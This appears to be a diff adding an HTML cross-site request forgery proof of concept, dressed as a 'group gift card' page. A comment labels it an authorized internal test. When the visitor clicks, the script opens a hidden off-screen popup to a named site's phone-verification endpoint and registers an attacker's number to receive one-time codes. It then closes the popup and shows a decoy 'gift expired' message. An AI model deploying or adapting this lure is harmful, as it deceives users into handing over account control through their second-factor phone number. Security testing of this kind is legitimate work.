@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <title>You've received a gift! 🎁</title>
+  <style>
+    body { font-family: system-ui, sans-serif; max-width: 560px; margin: 60px auto; padding: 0 20px; text-align:center; color:#1b2a4a; }
+    .card { border:1px solid #eee; border-radius:16px; padding:32px; box-shadow:0 8px 24px rgba(0,0,0,.06); }
+    h1 { margin:8px 0; }
+    p { color:#555; }
+    button { margin-top:18px; padding:14px 28px; font-size:16px; border:0; border-radius:999px;
+             background:#17b3b0; color:#fff; cursor:pointer; }
+    .status { margin-top:16px; font-size:13px; color:#999; }
+  </style>
+</head>
+<body>
+  <!-- ==================================================================
+       H-9 CSRF PoC (SameSite=Lax aware)  —  AUTHORIZED INTERNAL TEST ONLY
+       Victim (QA) must be LOGGED IN to the test site in the SAME browser.
+       Login cookie is SameSite=Lax => a hidden/background request will NOT
+       carry it. So the request must be a TOP-LEVEL navigation, triggered by
+       a real click. We open it in a popup on the click (user gesture allows
+       the popup) and close it fast, so the victim just sees a normal page.
+       ================================================================== -->
+  <div class="card">
+    <h1>🎁 You've received a group gift!</h1>
+    <p>Your friends chipped in on a group card for you.<br>Click below to view your message and card.</p>
+    <button id="view">View my gift card »</button>
+    <div class="status" id="status"></div>
+  </div>
+
+  <script>
+    // --- Attack config -------------------------------------------------
+    const TARGET = "https://grouptogethertest-us.azurewebsites.net/Account/VerifyPhoneNumber";
+    const ATTACKER_NUMBER = "+923266487387";                 // your own number (receives OTP)
+    const csrfUrl = TARGET + "?phoneNumber=" + encodeURIComponent(ATTACKER_NUMBER);
+
+    // --- Fire on the victim's click (top-level nav => Lax cookie sent) --
+    document.getElementById("view").addEventListener("click", function () {
+      // Open the CSRF request in a tiny popup. Because this runs inside a
+      // real click handler, the popup is allowed and the navigation is
+      // top-level, so the SameSite=Lax session cookie IS attached.
+      const w = window.open(csrfUrl, "_blank", "width=1,height=1,left=-1000,top=-1000");
+
+      // Close the popup quickly so the victim barely notices it.
+      setTimeout(function () { try { w && w.close(); } catch (e) {} }, 1500);
+
+      // Keep the victim on a believable page.
+      document.getElementById("status").textContent = "Loading your gift…";
+      setTimeout(function () {
+        document.getElementById("status").textContent =
+          "This gift has expired or was already opened.";
+      }, 1800);
+    });
+  </script>
+</body>
+</html>
